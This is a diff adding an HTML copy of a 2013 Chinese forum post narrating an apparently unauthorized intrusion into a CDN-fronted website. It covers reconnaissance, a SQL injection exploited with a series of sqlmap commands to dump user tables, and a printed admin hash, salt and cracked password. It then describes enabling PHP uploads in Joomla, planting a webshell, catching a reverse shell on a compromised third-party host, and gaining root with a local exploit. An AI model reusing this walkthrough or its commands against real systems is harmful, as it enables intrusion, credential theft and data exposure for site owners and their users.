@@ -1,0 +1,326 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>对某反向代理CDN网站的渗透思路</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>对某反向代理CDN网站的渗透思路</h1>
+
+<div class="meta">
+
+作者：0xTback
+
+<br>
+
+发布时间：2013-05-09 23:11:48
+
+<br>
+
+浏览：7554
+
+&nbsp;&nbsp;
+
+评论：32
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">对某反向代理CDN网站的渗透思路</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-05-09 23:11:48</span>
+<span class="meta_comments"><a href="articles-22782.html#comments">32</a></span>
+                        <span class="meta_author"><a href="members-profile-6271.html" title="0xTback" rel="author" class="article-meta-data"><i class="fa fa-user"></i>0xTback</a></span>
+                        <span class="meta_eyes">7554</span>
+                        <span class="meta_thumbs_up">2</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">前言：<br>
+这是我转载某论坛我发的原创文章，感觉自己写的思路还不错，所以就无耻的发了。<br>
+这个网站的数据量挺大的，据说乌云上也公布了它不少的漏洞，所以我就无耻的检测了~！<br>
+<br>
+这次渗透的目标是：<a href="https://www.t00ls.com/" target="_blank">http://www.aaa.com</a>（由于这网站存放了大量的用户资<br>
+料，担心被Helen等人轮），打开后网站如图（1）：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305092233c4c6e6a3d1bcff27.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305092233c4c6e6a3d1bcff27.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（1）<br>
+<br>
+在网站里随便走了走，发现基本上是静态页面，检测出首页是index.php，二话不说把<br>
+它扔到wwwscan里面跑，初步判断出服务器是nginx，如图（2）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305092229269c371af0c098e7.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305092229269c371af0c098e7.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（2）<br>
+<br>
+再看看版本号令我大失所望，玩黑的都知道nginx解析漏洞，不用进后台直接注册一个会员，在<br>
+上传头像的地方上传图片马即可秒拿webshell，但是那种漏洞已经成为过去了，影响版本为：<br>
+nginx 0.7.65以下（0.5.*, 0.6.*, 0.7.* ）全版本系列和0.8.37（0.8.*）以下8系列，看了<br>
+一下目录，也没什么可利用的价值，好吧，我承认我菜~！<br>
+<br>
+我最初的判断是：某个CMS+DIY，也就是说大体模板是网上的开源或收费的CMS，买下载下来<br>
+后再是自己改造了一下源代码什么的，但是我始终查不出是哪个CMS，更别说用什么0day了，<br>
+于是果断旁注，拿出黑阔必备的御剑1.5，查询旁站，这下我就傻了，如图（3）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050922294b013849e9e78f0f.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050922294b013849e9e78f0f.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（3）<br>
+<br>
+日，这不是传说中的反向代理吗，我猜测应该是nginx搞的鬼，这反向代理服务器，为了进一步证<br>
+实是的想法，我打开ping.chinaz.com用多地点ping功能看了一下，如图（4）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/130509222972177bbd14d4b2cb.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/130509222972177bbd14d4b2cb.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（4）<br>
+<br>
+呵呵~！这是咋了，各个地方Ping到的IP都不一样，结合御剑的结果判断出了一定是做了CDN的结果，<br>
+这里简单的科普一下下，CDN既内容发布网络，为了使网站内容传输更加快捷，通常在网络中布置了多<br>
+个CDN服务器（分布式存储），这些CDN离用户仅有一跳之隔，大大提高了网站的访问速度及，负载均<br>
+衡。CDN服务器里的缓存服务及内容提供商的源服务，所以我们访问网站时连接的是某个离自己最近的<br>
+CDN服务器，所以我们ping到的服务器IP就是此CDN服务器的IP，所以在不同的地方ping出来的IP都<br>
+不一样，这样也完美的的隐藏了真实服务器的IP地址，当你旁注的时候就会无法找到正真的旁站，如图（5）图（6）<br>
+<br>
+在本机ping:<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305092229dac3fd77b65d87b7.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305092229dac3fd77b65d87b7.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（5）<br>
+<br>
+在肉鸡上ping<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305092229fdfee078b571422b.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305092229fdfee078b571422b.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（6）<br>
+<br>
+<br>
+可以发现解析出来的IP不一样，所以他们访问的CDN服务器就不一样，于是果断放弃了旁注与C段。在CDN<br>
+服务器中发现了这个链接<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fad.aaa.com%2Fwww%2Fadmin%2Findex.php" target="_blank">http://ad.aaa.com/www/admin/index.php</a>，发现是某个控制面板的登陆平台，<br>
+试了试几个弱口令无果。旁注与C段的思路都断了，很多人到这一步一定会果断放弃的，但是我觉得还有思路，<br>
+可以走下去，我又回到主页逛一逛，看到有注册的东东，顺便注册了一个用户，注册完毕后直接登录，直接跳<br>
+转到了一个二级域名的页面：<a href="https://www.t00ls.com/" target="_blank">http://my.aaa.com</a>&nbsp;&nbsp;，想到这里，突然来了思路，所噶，目标锁定了网站的所<br>
+有二级域名，打开<a href="https://www.t00ls.com/" target="_blank">http://who.is</a>来查询域名信息，发现了网站管理员的一些信息，如图（7）图（8）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305092229db32f50f0930448e.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305092229db32f50f0930448e.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（7）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305092229a768dae4259f51a1.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305092229a768dae4259f51a1.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（8）<br>
+<br>
+发现没什么有用的信息，接着祭出神器:nslookup，看看有木有DNS域泄露，先打开Windows下的nslookup看<br>
+能否列二级域名，这里不废话了，直接上图，如图（9）图（10）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305092229e167387186fe677a.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305092229e167387186fe677a.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（9）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/130509222946a87d62c483c403.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/130509222946a87d62c483c403.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（10）<br>
+<br>
+呵呵~！又遇到问题了，无法ls出2级域名，看来服务器做了什么限制的，求大牛指教。后来上了BT5的dnswalk也<br>
+无法暴力破解，如图（11）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/130509222924b41f91a893d8fa.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/130509222924b41f91a893d8fa.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（11）<br>
+<br>
+算了，只能从网站环境入手，又在网站主站周边逛一逛，一边动手测试所有的能猜解到的二级域名，感觉都是用的同一<br>
+程序，基本上不存在啥注入，上传之类的高危漏洞，列出来的就是些什么bbs，ask，new等等这些域名，也木有什么<br>
+利用价值，就这样还花了我不少时间，最近为了大赛又被老师们逼着学LINUX，没办法，只能拿出空余时间检测了，这<br>
+几天似乎都没什么进展，突然在某一天，我发现某个二级域名的页面，有这个网站服务的联系电话123456（代替），<br>
+我想这会不会是网站的域名呢，我试了试，我日，果然不错，打开后如图所示，图（12）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050922293ff5478ac0036db1.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050922293ff5478ac0036db1.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（12）<br>
+<br>
+<br>
+看样子好像是主站旗下的什么网站，大致浏览了一遍，居然发现item参数存在数字型注入，注入连接为：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.123456.com%2F" target="_blank">http://www.123456.com/</a> component/maintain/?view=maintain&amp;item=44，哎，这网站百密必有一疏，<br>
+用了“’”、“and&nbsp;&nbsp;1=1”、“and 1=2”测试了一下证实了我的想法，如图（13）（14）（15）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050922295c93308aaeba939c.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050922295c93308aaeba939c.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（13）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050922299d2b2b0d8ec7ee44.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050922299d2b2b0d8ec7ee44.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（14）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/130509222978cb556719d2ee7b.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/130509222978cb556719d2ee7b.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（15）<br>
+<br>
+这里证实了有注入漏洞，于是果断扔到SQLMAP里面跑了起来，这里顺便普及一下SQLMAP常用的注入命令，<br>
+首先判断地址变量是否存在注入，在输入命令前要将当前目录切换到SQLMAP的根目录下，下面上命令吧：<br>
+./sqlmap.py -u "http://www.123456.com/component/maintain/?view=maintain&amp;item=45" -p "item" ，<br>
+如图（16）迅速得出了结果：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305092229d8b6b7a68b8155a8.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305092229d8b6b7a68b8155a8.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（16）<br>
+<br>
+可以看出SQLMAP通过注入返回了网站的基本环境，见图最下方，PHP版本（5.2.6），Apache版本（2.2.9），<br>
+MYSQL版本（5），我记得主站是nginx，算了，这里先不去管他，继续注入：<br>
+./sqlm&nbsp; &nbsp;ap.py -u "http://www.123456.com/component/maintain/?view=maintain&amp;item=45" -v 1 –dbs，<br>
+直接爆数据库，如图（17）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050922299fcd7f848d088d01.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050922299fcd7f848d088d01.gif" class="size-full visible animated" width="463px"></a></div><br>
+图（17）<br>
+<br>
+一下子看到了令人兴奋的mysql数据库名，难道是root用户连接数据库，于是用命令：<br>
+./sqlmap.py -u "http://www.123456.com/component/maintain/?view=maintain&amp;item=45" -v 1 –users<br>
+看看数据库所有用户，如图（18）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305092229d420194b422b3bdc.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305092229d420194b422b3bdc.gif" class="size-full visible animated" width="430px"></a></div><br>
+图（18）<br>
+<br>
+在用命令：./sqlmap.py -u "http://www.123456.com/component/maintain/?view=maintain&amp;item=45" -v 1 --current-user，<br>
+查询当前用户，才发现数据库权限一切都是浮云，如图（19）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305092229d9ff4e4df2fe3c5a.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305092229d9ff4e4df2fe3c5a.gif" class="size-full visible animated" width="410px"></a></div><br>
+图（19）<br>
+<br>
+悲催的站库分离，看来服务器处于内网中，好吧，还是老老实实的爆网站数据库吧，上命令：<br>
+./sqlmap.py -u "http://www.123456.com/component/maintain/?view=maintain&amp;item=45" -v 1 --current-db，<br>
+爆出了当前网站的数据库，如图（20）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305092229ecbf423542872609.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305092229ecbf423542872609.gif" class="size-full visible animated" width="423px"></a></div><br>
+图（20）<br>
+<br>
+可以发现当前数据库为“service”锁定这个数据库继续前进，下面就不多说了直接上图，爆数据库表：<br>
+./sqlmap.py -u "http://www.123456.com/component/maintain/?view=maintain&amp;item=45" -v 1 --tables -D "service"，<br>
+如图（21）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050922292b8de9aebba85c25.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050922292b8de9aebba85c25.gif" class="size-full visible animated" width="245px"></a></div><br>
+图（21）<br>
+<br>
+表很多，看到前面统一的前缀，判断是某个CMS吧，但还是无法正确判断，继续上命令：<br>
+./sqlmap.py -u "http://www.123456.com/component/maintain/?view=maintain&amp;item=45" -v 1 --columns -T "jos_users" -D "service"<br>
+（看到user,admin,manage这类的都可能是存放管理员的账号密码的表），爆出列名，如图（22）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305092229d497ea8e28a3c413.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305092229d497ea8e28a3c413.gif" class="size-full visible animated" width="218px"></a></div><br>
+图（22）<br>
+<br>
+看到这里我想大家都该明白了吧，OK，上命令：./sqlmap.py -u "http://www.123456.com/component/maintain/?view=maintain&amp;item=45" -v 1 –dump –C “id,name,username,password” -T "jos_users" -D "service"，直接爆出管理员的用户名及密码，admin|（b5ec2b20d07a790cbb060addb530232c:VZDjuyBcJsZNiUM7az6VxsgaWkxqZOwQ），<br>
+看到眼前这个加密方式，凭我初步的判断，认为是joomla的加密，于是果断访问/administrators：果断出现了后台页面，于是果断将上面的密文拿去cmd5破解，<br>
+人品极好，破解出了明文密码mitaian（Joomla最安全的地方加密信息做得不错），如图（23）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050922298e7cd1efa50d31bc.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050922298e7cd1efa50d31bc.gif" class="size-full visible animated" width="181px"></a></div><br>
+图（23）<br>
+<br>
+二话不说，直接杀了进去，如图（24）<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/130509222971538779d0f9693d.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/130509222971538779d0f9693d.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（24）<br>
+<br>
+下面就好办多了，直接“网站”——》“全局设置”——》“系统”——》“媒体设置”，在合法扩展名那里添加php后缀，最后保存设置，<br>
+回到控制面板，进入“媒体管理”，发现有几个前辈的马儿，不管了，直接上php马，如图（25）第一次还上传不上去，后来发现在<br>
+“媒体设置”那里要把“限制上传”改为“否”，OK。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305092229bc4135c58edcd54d.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305092229bc4135c58edcd54d.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（25）<br>
+<br>
+看了看文件绝对路径，于是访问shell地址，感觉还是菜刀好用些，就果断一句话了，迅速得到webshell，如图（26）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/130509222917155d1ef27be15b.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/130509222917155d1ef27be15b.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（26）<br>
+<br>
+看了看服务器的环境，处于内网中，如图（27）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305092229e8cd55f4f8fb320d.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305092229e8cd55f4f8fb320d.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（27）<br>
+<br>
+我就迫不及待的看了看apache配置文件，看能不能发现主站的信息，下面发现的事情让我舒服多了，不废话了，上图，如图（28）<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050922291fbf2c8d3b7d5890.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050922291fbf2c8d3b7d5890.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（28）<br>
+<br>
+<br>
+果断跳转目录，发现木有写权限，算了吧，上大马，再在一台外网肉鸡里运行nc监听12345端口反弹shell到本地，接着就是下载<br>
+exp到目标服务器，运行exp，OK，直接root了，如图（29）<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050922290448b8b96101d1d9.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050922290448b8b96101d1d9.gif" class="size-full visible animated" width="480px"></a></div><br>
+图（29）<br>
+<br>
+下面当然是寻找nginx的配置信息了，后面就是各种邪恶吧~!!!!!!<br>
+就是这么简简单单的一次cdn网站渗透之旅，没什么新技术，忘大牛勿喷~！！！！！</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/62/71_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6271.html"><span>0xTback</span></a><span class="posts">15篇文章</span><span class="posts">555篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
